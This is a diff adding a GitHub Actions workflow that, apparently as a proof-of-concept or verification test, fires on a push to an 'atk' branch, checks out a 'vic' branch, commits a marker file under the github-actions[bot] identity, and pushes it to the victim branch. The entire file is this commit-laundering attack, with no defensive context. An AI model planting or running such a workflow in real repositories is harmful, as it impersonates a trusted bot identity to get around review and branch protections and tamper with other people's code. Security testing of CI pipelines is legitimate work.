@@ -1,0 +1,18 @@
+name: vfy13f7991e
+on:
+  push:
+    branches: [vfy-atk-13f7991e]
+permissions:
+  contents: write
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: vfy-vic-13f7991e
+      - run: |
+          echo "BOT-LAUNDERED-13f7991e" > evil2-13f7991e.txt
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add evil2-13f7991e.txt && git commit -m "bot push 13f7991e" && git push origin HEAD:vfy-vic-13f7991e
